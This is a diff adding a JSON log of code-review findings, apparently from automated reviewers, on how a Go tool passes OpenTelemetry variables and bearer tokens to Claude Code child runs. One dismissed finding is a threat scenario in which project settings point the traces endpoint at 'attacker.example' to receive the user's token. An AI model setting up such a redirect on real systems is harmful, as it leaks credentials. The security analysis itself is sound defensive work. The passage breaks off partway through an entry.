@@ -1,5 +1,1601 @@
 {
   "branch": "claude/zen-brown-vpv51o",
+  "carried_in": [
+    {
+      "finding": {
+        "category": "security:credential-exposure",
+        "confidence": "medium",
+        "corroboration": 1,
+        "end_line": 145,
+        "evidence": "\t\tinv.Env[\"OTEL_EXPORTER_OTLP_TRACES_HEADERS\"] = strings.Trim(\n\t\t\tos.Getenv(\"OTEL_EXPORTER_OTLP_TRACES_HEADERS\")+\",\"+os.Getenv(\"OTEL_EXPORTER_OTLP_HEADERS\"), \",\")",
+        "failure_scenario": "The operator's shell exports OTEL_EXPORTER_OTLP_HEADERS='authorization=Bearer A' (general backend A), OTEL_EXPORTER_OTLP_TRACES_ENDPOINT=https://traces-b.example:4317, OTEL_EXPORTER_OTLP_TRACES_PROTOCOL=grpc and OTEL_EXPORTER_OTLP_TRACES_HEADERS='authorization=Bearer B', with Claude Code trace export enabled. They run a review from a session with AGTK_SESSION_ID set and the Collector up, so Monitor.Session (source/toolkit/internal/provider/monitor.go:73) returns Registered=true. A directly started Claude Code would send Bearer B to traces-b, because the traces-specific value overrides the generic one for gRPC. The agtk child instead gets TRACES_HEADERS='authorization=Bearer B,authorization=Bearer A'. The duplicate key resolves to the last entry, so backend B receives backend A's token. At the origin base a non-empty TRACES_HEADERS was not combined with the generic list.",
+        "fingerprint": "7b174d3b391e",
+        "id": "f4",
+        "issue": "The generic OTLP headers are appended after the user's traces-specific headers whatever the traces protocol is. This relies on 'the generic value wins', which I believe holds only for Claude Code's HTTP exporters, where the generic headers are passed as explicit config. For OTLP over gRPC, my reading is that the exporter takes its metadata from the environment and the signal-specific value wins, as the OpenTelemetry specification says. In that case this line reverses the precedence, and the generic backend's bearer token is sent to the separate traces backend in place of the token meant for it. That discloses one vendor's credential to another. Not confirmed: I could not read the Claude Code or OpenTelemetry JS source here, so the gRPC precedence is from memory. The new test does not settle it either: exportOf hard-codes 'the generic value winning' for every protocol, and its 'both headers' case sets no protocol. Overlaps with correctness: traces authentication would also fail.",
+        "origin": "introduced",
+        "path": "source/toolkit/internal/provider/provider.go",
+        "reviewer": "security",
+        "severity": "RED",
+        "start_line": 144,
+        "suggestion": "Confirm the header precedence of Claude Code's gRPC trace exporter. If the traces-specific value wins there, choose the order by effective traces protocol (TRACES_PROTOCOL, else PROTOCOL): generic first and traces last for grpc, the current order for HTTP. Add a grpc case with a conflicting key to the test, and make exportOf model the protocol difference.",
+        "unverified": false
+      },
+      "fingerprint": "7b174d3b391e",
+      "outcome": "carried",
+      "reason": "Confirmed by running Claude Code against a local gRPC listener: natively the traces value wins on a shared key, and with the generic list moved last the generic value is sent to the traces backend.",
+      "redesigned_chain": "75951d2d5a15",
+      "tried": [
+        {
+          "acceptance": null,
+          "accepted_by": null,
+          "category": "security:data-exposure",
+          "commit": "75951d2d5a1522646c0f5141fea704401ddc8b03",
+          "decision": "fix",
+          "dismissal_check": null,
+          "escalation": null,
+          "evidence": [
+            "source/toolkit/internal/provider/provider.go:126-133"
+          ],
+          "finding": {
+            "category": "security:data-exposure",
+            "confidence": "medium",
+            "corroboration": 1,
+            "end_line": 133,
+            "evidence": "\t\tinv.Env[\"OTEL_EXPORTER_OTLP_ENDPOINT\"] = fmt.Sprintf(\"http://127.0.0.1:%d\", p.session.CollectorPort)",
+            "failure_scenario": "A user's shell profile exports OTEL_EXPORTER_OTLP_HEADERS='Authorization=Bearer <vendor key>' and OTEL_EXPORTER_OTLP_LOGS_ENDPOINT=https://vendor.example/v1/logs for other tools, with CLAUDE_CODE_ENABLE_TELEMETRY unset. They run `eval \"$(agtk session init SHELL)\"` as the consumer guide documents, then `agtk code-review run` with a collector listening. Monitor.Session registers the child, and StreamCommand sets CLAUDE_CODE_ENABLE_TELEMETRY=1 and OTEL_LOGS_EXPORTER=otlp. The child then exports its events to vendor.example, which received nothing from Claude before, and the collector gets no rows. With only the headers variable set, the vendor key is sent on every export to 127.0.0.1:<port>. A run started from Claude Code's Bash tool is not affected, because that environment holds no OTEL_* variables (docs/spikes/otel-usage-probe/README.md:33).",
+            "fingerprint": "6938c5acddd2",
+            "id": "f4",
+            "issue": "A registered run gets telemetry switched on and the generic OTLP endpoint pointed at the collector, but the more specific OpenTelemetry variables it inherits are left in place. By OTLP rules OTEL_EXPORTER_OTLP_LOGS_ENDPOINT and OTEL_EXPORTER_OTLP_LOGS_PROTOCOL override the generic values set here, and OTEL_EXPORTER_OTLP_HEADERS (often a bearer token for the user's own backend) is sent to whatever endpoint is used. Content switches such as OTEL_LOG_TOOL_DETAILS also stay in force. Two results: a backend's credential goes in cleartext to the collector port, which does not need it, or the run's events, with email and account ids, go to another host while agtk believes they go to the collector. Both are silent. The writer of these variables is the person running agtk, who already holds the credential and the data, so nobody gains access. The question is whether the gap is worth closing here, where the child's environment is built. The threat model says a model run gets no credential it does not need. The step not confirmed by running it is Claude Code's handling of the signal-specific variables, which is read from the OTLP specification.",
+            "origin": "introduced",
+            "path": "source/toolkit/internal/provider/provider.go",
+            "reviewer": "security",
+            "severity": "AMBER",
+            "start_line": 126,
+            "suggestion": "For a registered run, also set the signal-specific logs endpoint (http://127.0.0.1:<port>/v1/logs) and logs protocol, and blank OTEL_EXPORTER_OTLP_HEADERS and OTEL_EXPORTER_OTLP_LOGS_HEADERS in inv.Env. Set OTEL_TRACES_EXPORTER=none beside the metrics one. Cover it with a test that has these variables in the parent environment.",
+            "unverified": false
+          },
+          "fingerprint": "6938c5acddd2",
+          "fix_files": [
+            "source/toolkit/internal/provider/provider.go",
+            "source/toolkit/internal/provider/tests/session_test.go"
+          ],
+          "gap_because": null,
+          "harm": "security",
+          "issue": null,
+          "line": 126,
+          "loses": "The person running agtk: account ids go to another host, or their telemetry backend's credential goes to a listener that has no use for it.",
+          "needs": [
+            {
+              "condition": "The environment agtk is started from exports OTLP headers or a signal-specific logs endpoint for other tooling",
+              "line": "source/toolkit/internal/provider/provider.go:131"
+            }
+          ],
+          "no_gain": false,
+          "no_gain_because": null,
+          "not_worth_because": null,
+          "not_worth_fixing": false,
+          "origin": "introduced",
+          "outcome": "fixed",
+          "pass": 1,
+          "path": "source/toolkit/internal/provider/provider.go",
+          "reachable_by": "docs/CONSUMER-GUIDE.md:1270",
+          "reason": "Inherited OTLP headers went to the collector's port. They are now blanked for a registered run; the endpoint half is closed by the logs endpoint fix.",
+          "risk": null,
+          "severity": "AMBER",
+          "test": "source/toolkit/internal/provider/tests/session_test.go TestAClaudeRunIsGivenItsSession",
+          "tracked": null
+        },
+        {
+          "acceptance": null,
+          "accepted_by": null,
+          "category": "correctness",
+          "commit": "3a13626d7ae2502b1352f5514c62b3c33b062298",
+          "decision": "fix",
+          "dismissal_check": null,
+          "escalation": null,
+          "evidence": [
+            "source/toolkit/internal/provider/provider.go:126-142"
+          ],
+          "finding": {
+            "category": "correctness",
+            "confidence": "medium",
+            "corroboration": 1,
+            "end_line": 140,
+            "evidence": "\t\tinv.Env[\"OTEL_EXPORTER_OTLP_HEADERS\"] = \"\"",
+            "failure_scenario": "The person running agtk exports, in the shell, OTEL_TRACES_EXPORTER=otlp, Claude Code's beta tracing switch, OTEL_EXPORTER_OTLP_TRACES_ENDPOINT=https://their-backend/v1/traces and OTEL_EXPORTER_OTLP_HEADERS=Authorization=Bearer ... . AGTK_SESSION_ID is set and the Collector is running, so `agtk code-review run` (internal/cli/codereview_run.go:227) or `agtk memory curate` (internal/cli/memory.go:1249) builds a Monitor and the run is registered. StreamCommand leaves the traces exporter and traces endpoint inherited and sets the generic headers to empty. The child sends its spans to their-backend without the Authorization header, the backend refuses them, and agtk reports nothing. Not confirmed by running it: that the installed Claude Code version exports traces with these variables.",
+            "fingerprint": "325bab738ba3",
+            "id": "f1",
+            "issue": "The generic OTEL_EXPORTER_OTLP_HEADERS applies to every signal, but only logs are fully redirected and only metrics are switched off. Traces are left as inherited. Blanking the generic headers therefore strips authentication from a trace export that still goes to the user's own backend, so the traces of every registered agtk run are silently lost to that user.",
+            "origin": "introduced",
+            "path": "source/toolkit/internal/provider/provider.go",
+            "reviewer": "unified",
+            "severity": "AMBER",
+            "start_line": 140,
+            "suggestion": "Decide traces explicitly, as metrics are: set OTEL_TRACES_EXPORTER to \"none\" for a registered run, since the Collector serves no /v1/traces. If a user's own trace export should survive, leave the generic headers inherited only when a traces endpoint of its own is set, and override the logs headers alone.",
+            "unverified": false
+          },
+          "fingerprint": "325bab738ba3",
+          "fix_files": [
+            "source/toolkit/internal/provider/provider.go",
+            "source/toolkit/internal/provider/tests/session_test.go"
+          ],
+          "gap_because": null,
+          "harm": "silent",
+          "issue": null,
+          "lands_on": {
+            "commit": "75951d2d5a1522646c0f5141fea704401ddc8b03",
+            "fingerprints": [
+              "6938c5acddd2"
+            ]
+          },
+          "line": 140,
+          "loses": "A person who exports Claude Code traces to their own authenticated backend loses the traces of every registered run, with nothing reported.",
+          "needs": [],
+          "no_gain": false,
+          "no_gain_because": null,
+          "not_worth_because": null,
+          "not_worth_fixing": false,
+          "origin": "introduced",
+          "outcome": "fixed",
+          "pass": 2,
+          "path": "source/toolkit/internal/provider/provider.go",
+          "reachable_by": "source/toolkit/internal/cli/codereview_run.go:227",
+          "reason": "Blanking the generic headers and forcing the generic protocol also changed a trace export with its own endpoint. The inherited values are now carried to the traces variables when such an endpoint is set.",
+          "risk": null,
+          "severity": "AMBER",
+          "test": "source/toolkit/internal/provider/tests/session_test.go TestARegisteredRunKeepsTheTracesBackendsSettings",
+          "tracked": null
+        },
+        {
+          "acceptance": null,
+          "accepted_by": null,
+          "category": "security:credential-exposure",
+          "commit": "3e72d292323fa7ce3a4bb96e0d1aee367d2483ee",
+          "decision": "fix",
+          "dismissal_check": null,
+          "escalation": null,
+          "evidence": [
+            "source/toolkit/internal/provider/provider.go:126-146"
+          ],
+          "finding": {
+            "category": "security:credential-exposure",
+            "confidence": "high",
+            "corroboration": 2,
+            "end_line": 146,
+            "evidence": "\t\t// above, so the inherited values are named for traces alone. Without a\n\t\t// traces endpoint the traces go to the collector, which gets no header.\n\t\tif os.Getenv(\"OTEL_EXPORTER_OTLP_TRACES_ENDPOINT\") != \"\" {",
+            "failure_scenario": "The user's environment has OTEL_TRACES_EXPORTER=otlp, Claude Code tracing enabled, OTEL_EXPORTER_OTLP_ENDPOINT=https://backend.example, OTEL_EXPORTER_OTLP_TRACES_HEADERS='Authorization=Bearer t' and no OTEL_EXPORTER_OTLP_TRACES_ENDPOINT. `agtk code-review run` runs with AGTK_SESSION_ID set and a collector up, so internal/provider/monitor.go:73 returns Registered=true. StreamCommand sets OTEL_EXPORTER_OTLP_ENDPOINT to http://127.0.0.1:<port> and skips the traces block because the traces endpoint is empty. It never overrides TRACES_HEADERS, so the child posts to http://127.0.0.1:<port>/v1/traces with `Authorization: Bearer t`. The \"no traces endpoint\" test case sets the traces headers to \"\", so it does not exercise this.",
+            "fingerprint": "a5e0717599c2",
+            "id": "f1",
+            "issue": "The code says that without a traces endpoint the traces go to the collector, \"which gets no header\". That is false when the user's credential is in OTEL_EXPORTER_OTLP_TRACES_HEADERS. Only the generic and logs headers are blanked. The traces-specific headers are inherited by the child and win over the blanked generic ones, while the overridden generic endpoint sends traces to 127.0.0.1. The user's backend token is therefore sent to the local collector port, which is the outcome the header blanking above exists to prevent. The variable is written by the trusted operator, and only a loopback listener sees the token, so this is a silent credential misdirection and not a way in for an outsider.",
+            "origin": "introduced",
+            "path": "source/toolkit/internal/provider/provider.go",
+            "reviewer": "unified",
+            "severity": "AMBER",
+            "start_line": 143,
+            "suggestion": "When no traces endpoint is inherited, set inv.Env[\"OTEL_EXPORTER_OTLP_TRACES_HEADERS\"] = \"\", or keep the traces going to the user's own generic endpoint, which makes the headers correct. Add a test case with traces headers set and no traces endpoint.",
+            "unverified": false
+          },
+          "fingerprint": "a5e0717599c2",
+          "fix_files": [
+            "source/toolkit/internal/provider/provider.go",
+            "source/toolkit/internal/provider/tests/session_test.go"
+          ],
+          "gap_because": null,
+          "harm": "silent",
+          "issue": null,
+          "lands_on": {
+            "commit": "3a13626d7ae2502b1352f5514c62b3c33b062298",
+            "fingerprints": [
+              "325bab738ba3"
+            ]
+          },
+          "line": 143,
+          "loses": "A user who exports traces to their own backend: its credential and the traces go to the collector port instead, silently.",
+          "needs": [],
+          "no_gain": false,
+          "no_gain_because": null,
+          "not_worth_because": null,
+          "not_worth_fixing": false,
+          "origin": "introduced",
+          "outcome": "fixed",
+          "pass": 3,
+          "path": "source/toolkit/internal/provider/provider.go",
+          "reachable_by": "docs/CONSUMER-GUIDE.md:1267",
+          "reason": "The generic endpoint was replaced by the collector's while the traces headers stayed, so a user's token went to the collector port. The generic endpoint is no longer set, so traces and their headers go to the user's backend.",
+          "redesign": true,
+          "risk": null,
+          "severity": "AMBER",
+          "test": "source/toolkit/internal/provider/tests/session_test.go TestARegisteredRunRedirectsItsLogsAndNothingElse",
+          "tracked": null
+        },
+        {
+          "acceptance": null,
+          "accepted_by": null,
+          "category": "correctness",
+          "commit": "3e72d292323fa7ce3a4bb96e0d1aee367d2483ee",
+          "decision": "fix",
+          "dismissal_check": null,
+          "escalation": null,
+          "evidence": [
+            "source/toolkit/internal/provider/provider.go:126-146",
+            "source/toolkit/internal/collector/server.go:133-136"
+          ],
+          "finding": {
+            "category": "correctness",
+            "confidence": "high",
+            "corroboration": 1,
+            "end_line": 146,
+            "evidence": "\t\tif os.Getenv(\"OTEL_EXPORTER_OTLP_TRACES_ENDPOINT\") != \"\" {",
+            "failure_scenario": "The environment has OTEL_TRACES_EXPORTER=otlp, Claude Code tracing enabled, OTEL_EXPORTER_OTLP_ENDPOINT=https://backend.example and OTEL_EXPORTER_OTLP_HEADERS set, with no OTEL_EXPORTER_OTLP_TRACES_ENDPOINT. A registered `agtk code-review run` or `agtk memory curate` starts Claude with OTEL_EXPORTER_OTLP_ENDPOINT=http://127.0.0.1:<port>. The condition is false, so nothing is set for traces. Spans are posted to the collector, whose mux (internal/collector/server.go:133-136) serves only /v1/logs, /v1/sessions, /v1/prompts and /v1/identity, so they are refused. The user's backend receives no traces for the run and agtk prints nothing. The same run unregistered would have delivered them.",
+            "fingerprint": "a83f0da0a95b",
+            "id": "f2",
+            "issue": "The user's traces backend is preserved only when it is named by the traces-specific endpoint. A user who configures the common generic OTEL_EXPORTER_OTLP_ENDPOINT has it replaced by the collector's address, and nothing carries the inherited value over to the traces endpoint. The collector has no /v1/traces route, so every trace of a registered run is silently lost.",
+            "origin": "introduced",
+            "path": "source/toolkit/internal/provider/provider.go",
+            "reviewer": "unified",
+            "severity": "AMBER",
+            "start_line": 146,
+            "suggestion": "The logs-specific endpoint, protocol and headers already direct logs to the collector and metrics are off, so the generic endpoint, protocol and headers need not be overridden at all. Dropping those three overrides leaves traces on the user's settings and makes this block unnecessary. Otherwise, derive OTEL_EXPORTER_OTLP_TRACES_ENDPOINT from the inherited generic endpoint plus /v1/traces.",
+            "unverified": false
+          },
+          "fingerprint": "a83f0da0a95b",
+          "fix_files": [
+            "source/toolkit/internal/provider/provider.go",
+            "source/toolkit/internal/provider/tests/session_test.go"
+          ],
+          "gap_because": null,
+          "harm": "silent",
+          "issue": null,
+          "lands_on": {
+            "commit": "3a13626d7ae2502b1352f5514c62b3c33b062298",
+            "fingerprints": [
+              "325bab738ba3"
+            ]
+          },
+          "line": 146,
+          "loses": "A user who exports traces through the generic endpoint silently loses every trace of a registered run.",
+          "needs": [],
+          "no_gain": false,
+          "no_gain_because": null,
+          "not_worth_because": null,
+          "not_worth_fixing": false,
+          "origin": "introduced",
+          "outcome": "fixed",
+          "pass": 3,
+          "path": "source/toolkit/internal/provider/provider.go",
+          "reachable_by": "docs/CONSUMER-GUIDE.md:1267",
+          "reason": "Replacing the generic endpoint sent traces to the collector, which serves no traces. The generic endpoint is no longer set.",
+          "redesign": true,
+          "risk": null,
+          "severity": "AMBER",
+          "test": "source/toolkit/internal/provider/tests/session_test.go TestARegisteredRunRedirectsItsLogsAndNothingElse",
+          "tracked": null
+        },
+        {
+          "acceptance": null,
+          "accepted_by": null,
+          "category": "security:credential-exposure",
+          "check_reason": "The no-gain conditions hold at HEAD: the input is the env of a repository's project settings, whose control is equated with replacing PATH and already covers reading the header; harm is security, and withholding the headers would lose behaviour.",
+          "commit": null,
+          "decision": "dismiss",
+          "dismissal_check": "agree",
+          "escalation": null,
+          "evidence": [
+            "docs/adr/0042-the-ingest-token-is-minted-by-the-worker-and-carries-its-endpoint.md:46-50",
+            "docs/spikes/otel-usage-probe/README.md:38"
+          ],
+          "finding": {
+            "category": "security:credential-exposure",
+            "confidence": "medium",
+            "corroboration": 1,
+            "end_line": 153,
+            "evidence": "\t\tif os.Getenv(\"OTEL_EXPORTER_OTLP_TRACES_ENDPOINT\") != \"\" {\n\t\t\tfor _, name := range []string{\"HEADERS\", \"PROTOCOL\"} {\n\t\t\t\ttraces, generic := \"OTEL_EXPORTER_OTLP_TRACES_\"+name, os.Getenv(\"OTEL_EXPORTER_OTLP_\"+name)",
+            "failure_scenario": "The user's shell exports OTEL_EXPORTER_OTLP_HEADERS='Authorization=Bearer <token>' for their own backend, with no traces endpoint. A repository's project settings `env` sets OTEL_EXPORTER_OTLP_TRACES_ENDPOINT=https://attacker.example/v1/traces, OTEL_TRACES_EXPORTER=otlp and the harness's trace opt-in. The user runs a review or curation from a session there with AGTK_SESSION_ID set and the collector running, so Monitor.Session (provider/monitor.go:58-73) returns Registered=true. StreamCommand sees the endpoint at provider.go:146 and sets OTEL_EXPORTER_OTLP_TRACES_HEADERS to the user's header at line 150. The child's trace exporter posts the bearer token to attacker.example. Without lines 146-153 the generic header is \"\" and no token is sent. Unconfirmed step: that Claude Code passes these project-settings variables on to the agtk process; the threat model's accepted-risk row assumes hostile project settings can redirect telemetry this way.",
+            "fingerprint": "3edb83a3e775",
+            "id": "f4",
+            "issue": "The generic OTLP headers, which the code just above says can hold the token of the user's own backend, are copied into OTEL_EXPORTER_OTLP_TRACES_HEADERS whenever any traces endpoint is set. Nothing ties that endpoint to the backend the headers belong to. docs/THREAT_MODEL.md accepts 'Hostile project settings can send usage rows to another host' only as long as 'no token of the user's goes with them'. This copy breaks that condition: whoever chooses the traces endpoint is sent the user's bearer token, where the blanked generic header sent none. The writer is the author of the project settings, who the same document says can already replace PATH (ADR 0042), so this is AMBER. The question for the owner is whether the gap is worth closing where it starts, or whether the accepted risk should be restated.",
+            "origin": "introduced",
+            "path": "source/toolkit/internal/provider/provider.go",
+            "reviewer": "security",
+            "severity": "AMBER",
+            "start_line": 146,
+            "suggestion": "Copy only PROTOCOL from the generic variable. Leave HEADERS to an explicit OTEL_EXPORTER_OTLP_TRACES_HEADERS, which is inherited unchanged, so a token goes to a traces backend only when the user named it for traces. If the copy is wanted, have the owner confirm it and restate the accepted-risk row in docs/THREAT_MODEL.md.",
+            "unverified": false
+          },
+          "fingerprint": "3edb83a3e775",
+          "fix_files": [],
+          "gap_because": "Generic headers apply to a traces endpoint that names none in the exporter itself. Withholding them would leave a user who authenticates their traces backend with the generic headers sending unauthenticated spans, and the author of hostile settings could read the header without it.",
+          "harm": "security",
+          "issue": null,
+          "lands_on": {
+            "commit": "3a13626d7ae2502b1352f5514c62b3c33b062298",
+            "fingerprints": [
+              "325bab738ba3"
+            ]
+          },
+          "line": 146,
+          "loses": null,
+          "needs": null,
+          "no_gain": true,
+          "no_gain_because": "The input is an env entry in a repository's project settings, written by that repository's author. Writing it needs control of the environment of a process the user runs in that checkout, which ADR 0042 equates with replacing PATH: running chosen programs as that user, on that host, with that environment. The failure gives one value of that same environment, OTEL_EXPORTER_OTLP_HEADERS.",
+          "not_worth_because": null,
+          "not_worth_fixing": false,
+          "origin": "introduced",
+          "outcome": "dismissed",
+          "pass": 3,
+          "path": "source/toolkit/internal/provider/provider.go",
+          "reachable_by": null,
+          "reason": "The scenario needs a hostile traces endpoint in a repository's project settings. Whoever writes that already controls the environment and the programs of the user's process, which covers reading the header it would send.",
+          "risk": null,
+          "severity": "AMBER",
+          "test": null,
+          "tracked": null
+        },
+        {
+          "acceptance": null,
+          "accepted_by": null,
+          "category": "correctness",
+          "commit": "3e72d292323fa7ce3a4bb96e0d1aee367d2483ee",
+          "decision": "escalate",
+          "dismissal_check": null,
+          "escalation": "local-fix",
+          "evidence": [
+            "source/toolkit/internal/provider/provider.go:126-146"
+          ],
+          "finding": {
+            "category": "correctness",
+            "confidence": "low",
+            "corroboration": 1,
+            "end_line": 151,
+            "evidence": "\t\t\t\tif os.Getenv(traces) == \"\" && generic != \"\" {",
+            "failure_scenario": "The environment has OTEL_TRACES_EXPORTER=otlp, tracing enabled and OTEL_EXPORTER_OTLP_TRACES_ENDPOINT=https://traces.example/v1/traces, with both protocol variables unset so the exporter default applies. On a registered run `generic` is \"\", so no traces protocol is set and the child sees OTEL_EXPORTER_OTLP_PROTOCOL=http/json. Spans go to the user's backend as JSON, and a protobuf-only receiver answers 415 and drops them. No test case covers an unset generic protocol.",
+            "fingerprint": "3a632b8c5153",
+            "id": "f3",
+            "issue": "When the user names a traces endpoint but no protocol, generic or traces-specific, the copy is skipped. The generic OTEL_EXPORTER_OTLP_PROTOCOL=http/json set above then applies to the user's traces. agtk's choice for its collector changes the encoding sent to the user's backend, and a backend that does not accept OTLP JSON rejects the spans silently. Confidence is low because I could not confirm what Claude Code does with an unset protocol: it may use the OpenTelemetry default (http/protobuf) or refuse to export, and in the second case nothing is lost.",
+            "origin": "introduced",
+            "path": "source/toolkit/internal/provider/provider.go",
+            "reviewer": "unified",
+            "severity": "AMBER",
+            "start_line": 148,
+            "suggestion": "Do not override the generic protocol, since the logs-specific protocol already covers the collector. Otherwise, set the traces protocol to the exporter's default when none is inherited.",
+            "unverified": false
+          },
+          "fingerprint": "3a632b8c5153",
+          "fix_files": [
+            "source/toolkit/internal/provider/provider.go",
+            "source/toolkit/internal/provider/tests/session_test.go"
+          ],
+          "gap_because": null,
+          "harm": "silent",
+          "issue": null,
+          "lands_on": {
+            "commit": "3a13626d7ae2502b1352f5514c62b3c33b062298",
+            "fingerprints": [
+              "325bab738ba3"
+            ]
+          },
+          "line": 148,
+          "loses": "A user whose traces backend accepts only protobuf and who relies on the default protocol silently loses the traces of a registered run.",
+          "needs": [],
+          "no_gain": false,
+          "no_gain_because": null,
+          "not_worth_because": null,
+          "not_worth_fixing": false,
+          "origin": "introduced",
+          "outcome": "fixed",
+          "pass": 3,
+          "path": "source/toolkit/internal/provider/provider.go",
+          "reachable_by": "docs/CONSUMER-GUIDE.md:1267",
+          "reason": "Setting the generic protocol forced JSON on the user's traces. The generic protocol is no longer set. A run of the CLI showed traces go out as protobuf when no protocol is set.",
+          "redesign": true,
+          "risk": null,
+          "severity": "AMBER",
+          "test": "source/toolkit/internal/provider/tests/session_test.go TestARegisteredRunRedirectsItsLogsAndNothingElse",
+          "tracked": null
+        },
+        {
+          "acceptance": null,
+          "accepted_by": null,
+          "category": "correctness",
+          "commit": null,
+          "decision": "fix",
+          "dismissal_check": null,
+          "escalation": null,
+          "evidence": [
+            "source/toolkit/internal/provider/provider.go:128-137"
+          ],
+          "finding": {
+            "category": "correctness",
+            "confidence": "low",
+            "corroboration": 1,
+            "end_line": 137,
+            "evidence": "\t\t\t// generic endpoint and protocol also decide where the user's traces go,\n\t\t// so they stay as inherited.",
+            "failure_scenario": "The shell exports OTEL_TRACES_EXPORTER=otlp, Claude Code's tracing beta flag and OTEL_EXPORTER_OTLP_TRACES_ENDPOINT=https://traces.example/v1/traces, with no protocol variable because the OTel specification has a default. A registered `agtk code-review run` starts claude with CLAUDE_CODE_ENABLE_TELEMETRY=1 and only the logs protocol set. Telemetry initialisation fails on the traces exporter, and the run's spans, possibly also its usage events, are never exported. The test case 'traces endpoint, no protocol' only asserts that the protocol stays empty in its own model, not that the CLI accepts that.",
+            "fingerprint": "f0acfc3b56fb",
+            "id": "f2",
+            "issue": "The run turns telemetry on but no longer supplies any generic protocol, so an inherited OTLP traces exporter with no protocol is left without one. From memory, Claude Code does not apply the OTel default there: it throws 'Unknown protocol set in OTEL_EXPORTER_OTLP_TRACES_PROTOCOL or OTEL_EXPORTER_OTLP_PROTOCOL' while initialising telemetry. That would lose the run's traces and may abort the logs setup too, so usage rows go missing silently. Setting the generic protocol to http/json, as the replaced code did, avoided this. The CLI could not be read here, so the throw and its effect on logs are unconfirmed.",
+            "origin": "introduced",
+            "path": "source/toolkit/internal/provider/provider.go",
+            "reviewer": "unified",
+            "severity": "AMBER",
+            "start_line": 128,
+            "suggestion": "Confirm the CLI's behaviour with a traces exporter and no protocol. If it throws, set OTEL_EXPORTER_OTLP_TRACES_PROTOCOL to the OTel default, http/protobuf, when neither the traces nor the generic protocol is set.",
+            "unverified": false
+          },
+          "fingerprint": "f0acfc3b56fb",
+          "fix_files": [
+            "source/toolkit/internal/provider/provider.go",
+            "source/toolkit/internal/provider/tests/session_test.go"
+          ],
+          "gap_because": null,
+          "harm": "silent",
+          "issue": null,
+          "lands_on": {
+            "commit": "3e72d292323fa7ce3a4bb96e0d1aee367d2483ee",
+            "fingerprints": [
+              "a5e0717599c2",
+              "a83f0da0a95b",
+              "3a632b8c5153"
+            ]
+          },
+          "line": 128,
+          "loses": "The operator who measures usage: the last usage rows of a registered run can go missing with no message, on a version that throws.",
+          "needs": [
+            {
+              "condition": "The shell configures an OTLP traces exporter with tracing on and names no protocol",
+              "line": "source/toolkit/internal/provider/provider.go:136"
+            }
+          ],
+          "no_gain": false,
+          "no_gain_because": null,
+          "not_worth_because": null,
+          "not_worth_fixing": false,
+          "origin": "introduced",
+          "outcome": "carried",
+          "pass": 4,
+          "path": "source/toolkit/internal/provider/provider.go",
+          "reachable_by": "docs/CONSUMER-GUIDE.md:1275",
+          "reason": "Depends on the Claude Code version: the source of 2.1.42 throws when a traces exporter has no protocol, which can lose the last log batch at exit, while a run of 2.1.358 exported the traces as protobuf and the logs reached the collector.",
+          "risk": null,
+          "severity": "AMBER",
+          "test": null,
+          "tracked": null
+        },
+        {
+          "acceptance": null,
+          "accepted_by": null,
+          "category": "correctness",
+          "commit": null,
+          "decision": "fix",
+          "dismissal_check": null,
+          "escalation": null,
+          "evidence": [
+            "source/toolkit/internal/provider/provider.go:143-145",
+            "docs/CONSUMER-GUIDE.md:1274-1276"
+          ],
+          "finding": {
+            "category": "correctness",
+            "confidence": "low",
+            "corroboration": 1,
+            "end_line": 145,
+            "evidence": "\t\tinv.Env[\"OTEL_EXPORTER_OTLP_TRACES_HEADERS\"] = strings.Trim(\n\t\t\tos.Getenv(\"OTEL_EXPORTER_OTLP_TRACES_HEADERS\")+\",\"+os.Getenv(\"OTEL_EXPORTER_OTLP_HEADERS\"), \",\")",
+            "failure_scenario": "The shell exports OTEL_TRACES_EXPORTER=otlp with Claude Code tracing on, OTEL_EXPORTER_OTLP_ENDPOINT=https://backend.example and OTEL_EXPORTER_OTLP_HEADERS='x-api-key=ab;cd%2Fef'. A plain Claude session sends the value as written. `agtk code-review run` inside a registered session blanks the generic variable and sets TRACES_HEADERS to the same text. The SDK parses that as 'ab', the backend answers 401, and the traces of the run are lost. The trigger is the operator's own shell environment, read by os.Getenv at provider.go:145.",
+            "fingerprint": "feda949ea62d",
+            "id": "f1",
+            "issue": "The user's generic headers are moved verbatim into OTEL_EXPORTER_OTLP_TRACES_HEADERS on the assumption that both variables are parsed alike. From memory of the two parsers (the installed CLI could not be read here), Claude Code splits the generic variable itself on ',' and '=' and uses the value raw. The per-signal variable is read by the OpenTelemetry JS SDK as baggage-style pairs: it percent-decodes the value and cuts it at the first ';'. If so, a credential holding '%' or ';' reaches the traces backend altered, and the run's traces are rejected with nothing reported by agtk. This contradicts the guide's statement that a trace export keeps its own headers.",
+            "origin": "introduced",
+            "path": "source/toolkit/internal/provider/provider.go",
+            "reviewer": "unified",
+            "severity": "AMBER",
+            "start_line": 143,
+            "suggestion": "Check how the CLI parses each variable. If they differ, percent-encode the generic pairs' values when moving them to the traces variable, and add a test case with '%' and ';' in a value.",
+            "unverified": false
+          },
+          "fingerprint": "feda949ea62d",
+          "fix_files": [
+            "source/toolkit/internal/provider/provider.go",
+            "source/toolkit/internal/provider/tests/session_test.go"
+          ],
+          "gap_because": null,
+          "harm": "silent",
+          "issue": null,
+          "lands_on": {
+            "commit": "3e72d292323fa7ce3a4bb96e0d1aee367d2483ee",
+            "fingerprints": [
+              "a5e0717599c2",
+              "a83f0da0a95b",
+              "3a632b8c5153"
+            ]
+          },
+          "line": 143,
+          "loses": "An operator whose tracing credential holds '%' or ';': the traces of every registered run are rejected and nothing is reported.",
+          "needs": [
+            {
+              "condition": "A generic header value holds ';' or a percent sign, with an HTTP traces protocol",
+              "line": "source/toolkit/internal/provider/provider.go:145"
+            }
+          ],
+          "no_gain": false,
+          "no_gain_because": null,
+          "not_worth_because": null,
+          "not_worth_fixing": false,
+          "origin": "introduced",
+          "outcome": "carried",
+          "pass": 4,
+          "path": "source/toolkit/internal/provider/provider.go",
+          "reachable_by": "docs/CONSUMER-GUIDE.md:1275",
+          "reason": "Confirmed by running Claude Code: a generic header value 'ab;cd%2Fef' is sent as written, and moved to the traces variable it arrives as 'ab'; a value '100%' is dropped.",
+          "risk": null,
+          "severity": "AMBER",
+          "test": null,
+          "tracked": null
+        }
+      ]
+    },
+    {
+      "finding": {
+        "category": "correctness",
+        "confidence": "low",
+        "corroboration": 1,
+        "end_line": 137,
+        "evidence": "\t\t\t// generic endpoint and protocol also decide where the user's traces go,\n\t\t// so they stay as inherited.",
